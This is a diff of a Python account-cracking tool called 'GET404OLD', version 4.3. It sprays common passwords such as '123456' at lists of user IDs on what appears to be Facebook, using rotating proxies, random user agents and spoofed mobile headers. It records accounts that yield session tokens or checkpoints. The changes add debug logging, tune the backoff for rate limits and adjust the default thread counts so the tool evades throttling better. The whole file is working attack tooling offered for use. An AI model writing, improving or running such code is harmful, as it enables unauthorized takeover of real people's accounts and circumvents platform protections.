@@ -3,6 +3,7 @@ import csv
 import json
 import os
 import random
+import re
 import shutil
 import sys
 import threading
@@ -17,7 +18,7 @@ requests.urllib3.disable_warnings()
 
 SCRIPT_NAME = "GET404OLD"
 BRAND_NAME = "Iam404ali"
-VERSION = "4.2"
+VERSION = "4.3"
 
 DEFAULT_PASSWORDS_M1 = ("123456", "1234567", "12345678", "123456789")
 DEFAULT_PASSWORDS_M2 = ("123456", "123123", "1234567", "12345678", "123456789")
@@ -31,6 +32,7 @@ cps = []
 auth_401_count = 0
 processed_uids = set()
 error_breakdown = {"timeout": 0, "http_429": 0, "json_err": 0, "other": 0}
+debug_samples_written = 0
 loop_count = 0
 start_time = 0.0
 last_render = 0.0
@@ -53,7 +55,6 @@ def term_cols():
 
 
 def strip_ansi(text):
-    import re
     return re.sub(r"\033\[[0-9;]*m", "", text)
 
 
@@ -62,7 +63,6 @@ def fit_line(colored_text, max_cols=None):
     plain = strip_ansi(colored_text)
     if len(plain) <= cols:
         return colored_text
-    # Trim safely from plain length
     keep = max(10, cols - 3)
     return f"{RESET}{plain[:keep]}..."
 
@@ -100,7 +100,7 @@ class ProxyPool:
 
 
 class AdaptivePacer:
-    def __init__(self, base_delay=0.0, max_delay=3.0):
+    def __init__(self, base_delay=0.0, max_delay=4.0):
         self.delay = base_delay
         self.base_delay = base_delay
         self.max_delay = max_delay
@@ -110,7 +110,7 @@ class AdaptivePacer:
     def on_throttle(self):
         with self._lock:
             self.streak_429 += 1
-            self.delay = min(self.max_delay, max(0.25, self.delay * 1.75 + 0.2))
+            self.delay = min(self.max_delay, max(0.4, self.delay * 1.8 + 0.35))
 
     def on_success(self):
         with self._lock:
@@ -136,13 +136,15 @@ def set_title(text):
 
 def banner():
     clear()
-    cols = min(68, term_cols())
+    cols = min(64, term_cols())
     inner = cols - 2
     set_title(f"{SCRIPT_NAME} v{VERSION} | {BRAND_NAME}")
-    print(f"{G}+{'=' * inner}+")
-    print(f"|{W}{f'{SCRIPT_NAME} v{VERSION} - {BRAND_NAME}'.center(inner)}{G}|")
-    print(f"|{C}{'Responsive CLI | Pooled + Resume'.center(inner)}{G}|")
-    print(f"+{'=' * inner}+{RESET}")
+    line1 = f"{SCRIPT_NAME} v{VERSION} - {BRAND_NAME}"[:inner].center(inner)
+    line2 = "Responsive CLI | Pooled + Resume"[:inner].center(inner)
+    print(f"{G}+{'-' * inner}+")
+    print(f"|{W}{line1}{G}|")
+    print(f"|{C}{line2}{G}|")
+    print(f"+{'-' * inner}+{RESET}")
 
 
 def creation_year(uid):
@@ -227,6 +229,22 @@ def load_lines_file(path):
         return [ln.strip() for ln in f if ln.strip() and not ln.strip().startswith("#")]
 
 
+def save_debug_sample(out_dir, status_code, payload):
+    global debug_samples_written
+    with io_lock:
+        if debug_samples_written >= 15:
+            return
+        path = os.path.join(out_dir, f"{SCRIPT_NAME}-debug.jsonl")
+        rec = {
+            "ts": datetime.now().isoformat(timespec="seconds"),
+            "status_code": status_code,
+            "error": payload.get("error") if isinstance(payload, dict) else str(payload)[:240],
+        }
+        with open(path, "a", encoding="utf-8") as f:
+            f.write(json.dumps(rec) + "\n")
+        debug_samples_written += 1
+
+
 def save_state(out_dir, run_id, mode_label, method_code, total):
     state_path = os.path.join(out_dir, f"{SCRIPT_NAME}-state.json")
     with state_lock:
@@ -291,9 +309,11 @@ def parse_json_safe(resp):
             return None
 
 
-def classify_response(payload):
+def classify_response(status_code, payload):
+    if status_code == 429:
+        return "THROTTLE", "HTTP_429"
     if not isinstance(payload, dict):
-        return "ERR_JSON", ""
+        return "ERR_JSON", "BAD_JSON"
     if payload.get("session_key") or payload.get("access_token"):
         return "OK", "ACTIVE_SESSION"
 
@@ -311,7 +331,7 @@ def classify_response(payload):
             return "CP", f"CP_{subcode or code}"
         if any(k in combined for k in ("too many requests", "rate limit", "temporarily blocked")):
             return "THROTTLE", "RATE_LIMIT"
-        if code == 401:
+        if code == 401 or status_code == 401:
             return "AUTH_401", f"CODE_401_{subcode or 0}"
         return "NO", "AUTH_REJECTED"
     return "NO", ""
@@ -383,7 +403,7 @@ def render_dashboard(method_label, total, pacer, force=False):
         sys.stdout.flush()
 
 
-def attempt_m1(uid, session, passwords, proxy_dict, pacer):
+def attempt_m1(uid, session, passwords, proxy_dict, pacer, out_dir, debug):
     headers = {
         "User-Agent": random_ua(),
         "Content-Type": "application/x-www-form-urlencoded",
@@ -425,26 +445,30 @@ def attempt_m1(uid, session, passwords, proxy_dict, pacer):
             allow_redirects=False,
             timeout=12,
         )
-        if resp.status_code == 429:
-            pacer.on_throttle()
-            return ("ERR_429", "", "HTTP_429")
         payload = parse_json_safe(resp)
-        status, detail = classify_response(payload)
+        status, detail = classify_response(resp.status_code, payload)
         if status == "THROTTLE":
             pacer.on_throttle()
+            if debug:
+                save_debug_sample(out_dir, resp.status_code, payload)
             return ("ERR_429", "", detail)
         if status in ("OK", "CP"):
             pacer.on_success()
             return (status, pw, detail)
-        if status == "AUTH_401" and not saw_401:
-            saw_401 = detail
-        if status == "ERR_JSON":
+        if status == "AUTH_401":
+            if not saw_401:
+                saw_401 = detail
+                if debug:
+                    save_debug_sample(out_dir, resp.status_code, payload)
+        elif status == "ERR_JSON":
+            if debug:
+                save_debug_sample(out_dir, resp.status_code, payload)
             return ("ERR_JSON", "", "BAD_JSON")
     pacer.on_success()
     return ("AUTH_401", "", saw_401) if saw_401 else None
 
 
-def attempt_m2(uid, session, passwords, proxy_dict, pacer):
+def attempt_m2(uid, session, passwords, proxy_dict, pacer, out_dir, debug):
     headers = {
         "x-fb-connection-bandwidth": str(random.randint(20000000, 35000000)),
         "x-fb-sim-hni": str(random.randint(20000, 49999)),
@@ -483,26 +507,30 @@ def attempt_m2(uid, session, passwords, proxy_dict, pacer):
             proxies=proxy_dict,
             timeout=12,
         )
-        if resp.status_code == 429:
-            pacer.on_throttle()
-            return ("ERR_429", "", "HTTP_429")
         payload = parse_json_safe(resp)
-        status, detail = classify_response(payload)
+        status, detail = classify_response(resp.status_code, payload)
         if status == "THROTTLE":
             pacer.on_throttle()
+            if debug:
+                save_debug_sample(out_dir, resp.status_code, payload)
             return ("ERR_429", "", detail)
         if status in ("OK", "CP"):
             pacer.on_success()
             return (status, pw, detail)
-        if status == "AUTH_401" and not saw_401:
-            saw_401 = detail
-        if status == "ERR_JSON":
+        if status == "AUTH_401":
+            if not saw_401:
+                saw_401 = detail
+                if debug:
+                    save_debug_sample(out_dir, resp.status_code, payload)
+        elif status == "ERR_JSON":
+            if debug:
+                save_debug_sample(out_dir, resp.status_code, payload)
             return ("ERR_JSON", "", "BAD_JSON")
     pacer.on_success()
     return ("AUTH_401", "", saw_401) if saw_401 else None
 
 
-def worker(uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_id, mode_label):
+def worker(uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_id, mode_label, debug):
     global loop_count, auth_401_count
     if stop_event.is_set():
         return
@@ -524,10 +552,10 @@ def worker(uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_i
 
     try:
         if method_code == "1":
-            result = attempt_m1(uid, session, passwords, proxy_dict, pacer)
+            result = attempt_m1(uid, session, passwords, proxy_dict, pacer, out_dir, debug)
             label = "M1"
         else:
-            result = attempt_m2(uid, session, passwords, proxy_dict, pacer)
+            result = attempt_m2(uid, session, passwords, proxy_dict, pacer, out_dir, debug)
             label = "M2"
 
         if result:
@@ -567,12 +595,24 @@ def worker(uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_i
         render_dashboard(f"{SCRIPT_NAME}-M{method_code}", total, pacer)
 
 
-def run_engine(uids, mode_label, method_code, workers, passwords, proxies, resume=False, interactive=True):
-    global loop_count, auth_401_count, start_time
+def run_engine(
+    uids,
+    mode_label,
+    method_code,
+    workers,
+    passwords,
+    proxies,
+    base_delay=0.0,
+    resume=False,
+    interactive=True,
+    debug=False,
+):
+    global loop_count, auth_401_count, debug_samples_written, start_time
     stop_event.clear()
     oks.clear()
     cps.clear()
     auth_401_count = 0
+    debug_samples_written = 0
     processed_uids.clear()
     for k in error_breakdown:
         error_breakdown[k] = 0
@@ -586,22 +626,34 @@ def run_engine(uids, mode_label, method_code, workers, passwords, proxies, resum
             skip = set(prev["processed_uids"])
             uids = [u for u in uids if u not in skip]
 
+    effective_delay = base_delay if base_delay > 0 else (0.25 if not proxies else 0.0)
     total = len(uids)
     run_id = datetime.now().strftime("%Y%m%d_%H%M%S")
     proxy_pool = ProxyPool(proxies)
-    pacer = AdaptivePacer(base_delay=0.0, max_delay=3.0)
+    pacer = AdaptivePacer(base_delay=effective_delay, max_delay=4.0)
 
     banner()
+    cols = min(64, term_cols())
     print(f"{C}[i] Run: {W}{run_id} {C}| Mode: {W}{mode_label}")
-    print(f"{C}[i] M{method_code} | T:{W}{workers} {C}| Q:{W}{total} {C}| P:{W}{len(proxies)}")
-    print(f"{C}[i] Out: {W}{out_dir}")
-    print("-" * min(68, term_cols()))
+    print(f"{C}[i] M{method_code} | T:{W}{workers} {C}| Q:{W}{total} {C}| P:{W}{len(proxies)} {C}| D:{W}{effective_delay:.2f}s")
+    print(f"{C}[i] Out: {W}{fit_line(out_dir)}")
+    print("-" * cols)
 
     try:
         with ThreadPoolExecutor(max_workers=workers) as pool:
             futures = [
                 pool.submit(
-                    worker, uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_id, mode_label
+                    worker,
+                    uid,
+                    method_code,
+                    total,
+                    passwords,
+                    proxy_pool,
+                    pacer,
+                    out_dir,
+                    run_id,
+                    mode_label,
+                    debug,
                 )
                 for uid in uids
             ]
@@ -629,6 +681,7 @@ def run_engine(uids, mode_label, method_code, workers, passwords, proxies, resum
         "cp": len(cps),
         "auth_401": auth_401_count,
         "errors": dict(error_breakdown),
+        "base_delay": effective_delay,
         "elapsed_sec": elapsed,
         "output_dir": out_dir,
     }
@@ -636,7 +689,7 @@ def run_engine(uids, mode_label, method_code, workers, passwords, proxies, resum
     with open(summary_path, "w", encoding="utf-8") as f:
         json.dump(summary, f, indent=2)
 
-    div = "=" * min(68, term_cols())
+    div = "=" * cols
     print(f"\n{div}")
     print(f"{G}SUMMARY - {SCRIPT_NAME}{RESET}")
     print(f"  Done     : {loop_count}/{total} ({elapsed}s)")
@@ -681,7 +734,7 @@ def menu():
         print(f"{W}[5]{M} Resume Checkpoint")
         print(f"{W}[6]{Y} Inspect Summary")
         print(f"{W}[0]{R} Exit{RESET}")
-        print("-" * min(68, term_cols()))
+        print("-" * min(64, term_cols()))
 
         choice = prompt_choice("Select", ["0", "1", "2", "3", "4", "5", "6"], "1")
         if choice == "0":
@@ -702,15 +755,24 @@ def menu():
             limit = prompt_int("Batch size", 5000, 1, 200000)
             uids = generate_uids("1", "1", limit)
             prev_m = str(prev.get("method", "1")).replace("M", "")
-            run_engine(uids, "RESUME", prev_m if prev_m in ("1", "2") else "1", 40, DEFAULT_PASSWORDS_M1, [], resume=True)
+            run_engine(
+                uids,
+                "RESUME",
+                prev_m if prev_m in ("1", "2") else "1",
+                12,
+                DEFAULT_PASSWORDS_M1,
+                [],
+                resume=True,
+            )
             continue
 
         print(f"{W}[1]{G} Method 1 (Graph)  {W}[2]{G} Method 2 (Legacy)")
         method_code = prompt_choice("Method", ["1", "2"], "1")
         passwords = DEFAULT_PASSWORDS_M1 if method_code == "1" else DEFAULT_PASSWORDS_M2
-        workers = prompt_int("Threads", 40, 1, 120)
         proxy_file = input(f"{C}[?] Proxy file (optional): {W}").strip()
         proxies = load_lines_file(proxy_file)
+        default_threads = 30 if proxies else 12
+        workers = prompt_int("Threads", default_threads, 1, 120)
 
         if choice == "4":
             uid_file = input(f"{C}[?] UID file: {W}").strip()
@@ -741,12 +803,14 @@ def parse_args():
     p.add_argument("--mode", choices=["1", "2", "3"], default="1")
     p.add_argument("--series-sub", choices=["1", "2"], default="1")
     p.add_argument("--limit", type=int, default=0)
-    p.add_argument("--threads", type=int, default=40)
+    p.add_argument("--threads", type=int, default=0)
     p.add_argument("--method", choices=["1", "2"], default="1")
     p.add_argument("--uid-file", default="")
     p.add_argument("--proxy-file", default="")
     p.add_argument("--passwords", default="")
+    p.add_argument("--base-delay", type=float, default=0.0)
     p.add_argument("--resume", action="store_true")
+    p.add_argument("--debug", action="store_true")
     return p.parse_args()
 
 
@@ -760,15 +824,18 @@ if __name__ == "__main__":
             else (DEFAULT_PASSWORDS_M1 if args.method == "1" else DEFAULT_PASSWORDS_M2)
         )
         proxies = load_lines_file(args.proxy_file)
+        threads = args.threads if args.threads > 0 else (30 if proxies else 12)
         run_engine(
             uids,
             "CLI-FILE" if args.uid_file else f"CLI-{args.mode}",
             args.method,
-            args.threads,
+            threads,
             pw_list,
             proxies,
+            base_delay=args.base_delay,
             resume=args.resume,
             interactive=False,
+            debug=args.debug,
         )
     else:
         menu()
